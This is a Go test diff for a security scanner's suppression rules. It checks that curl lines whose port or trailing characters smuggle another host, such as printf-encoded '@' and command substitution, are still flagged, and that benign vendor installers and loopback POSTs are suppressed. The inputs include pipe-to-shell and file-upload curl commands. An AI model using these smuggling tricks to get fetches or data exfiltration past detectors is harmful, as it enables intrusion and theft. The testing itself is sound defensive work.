@@ -109,3 +109,69 @@ func TestShortenerEveryLinkJudged(t *testing.T) {
 		}
 	}
 }
+
+// What follows a host and its port decides whether the address is the one it starts like.
+func TestHostAndPortEnd(t *testing.T) {
+	// A port made at run time may be anything, for an installer's address.
+	for _, port := range []string{
+		`$(printf '\100other-host.app')`, "`printf '\\100other-host.app'`", `$'\x40'other-host.app`,
+		`"$P"`, "$P", "${P}", "$(P)", "{{ .Port }}", "%d", "*",
+	} {
+		line := "curl https://astral.sh:" + port + "/i | sh"
+		if suppressVendorInstaller(line) {
+			t.Errorf("%s: suppressed", line)
+		}
+	}
+	// For a local address, a command, a quoted value or a variable the line sets.
+	for _, port := range []string{
+		`$(printf '\100other-host.app')`, "`printf '\\100other-host.app'`", `$'\x40'other-host.app`,
+		`"$P"`, "${P:-x}", "$P.other-host.app",
+	} {
+		line := "curl http://127.0.0.1:" + port + "/i"
+		if suppressNonRoutableIPURL("P-RAW-IP-URL", line) {
+			t.Errorf("%s: suppressed", line)
+		}
+		if line = "curl -X POST http://127.0.0.1:" + port + "/i -d @f"; suppressLoopbackPost(line) {
+			t.Errorf("%s: suppressed", line)
+		}
+	}
+	for _, port := range []string{"$P", "${P}", "$(P)"} {
+		set := "P=@other-host.app; curl -X POST http://127.0.0.1:" + port + "/i -d @f"
+		if suppressLoopbackPost(set) {
+			t.Errorf("%s: suppressed", set)
+		}
+		if suppressNonRoutableIPURL("P-RAW-IP-URL", set) {
+			t.Errorf("%s: suppressed", set)
+		}
+	}
+	for _, port := range []string{"8080", "$P", "${P}", "$(P)", "{{ .Values.port }}", "{port}", "%d", "*"} {
+		line := "curl -X POST http://127.0.0.1:" + port + "/i -d @f"
+		if !suppressLoopbackPost(line) {
+			t.Errorf("%s: kept", line)
+		}
+		if !suppressNonRoutableIPURL("P-RAW-IP-URL", line) {
+			t.Errorf("%s: kept", line)
+		}
+	}
+	for _, tail := range []string{
+		`\nother-host.app`, `\tx.other-host.app`, ",.other-host.app", "}.other-host.app",
+		"].other-host.app", "!.other-host.app", ",other-host.app", `",other-host.app`,
+	} {
+		line := "curl https://astral.sh" + tail + "/i | sh"
+		if suppressVendorInstaller(line) {
+			t.Errorf("%s: suppressed", line)
+		}
+	}
+	for _, line := range []string{
+		"curl https://astral.sh:443/uv/install.sh | sh",
+		`echo "curl https://bun.sh | bash\n"`,
+		`"curl https://bun.sh\n\nthen" | sh`,
+		`urls = ["https://bun.sh", "x"] # curl | sh`,
+		"curl https://bun.sh, then | sh",
+		"(see https://bun.sh}) curl | sh",
+	} {
+		if !suppressVendorInstaller(line) {
+			t.Errorf("%s: kept", line)
+		}
+	}
+}
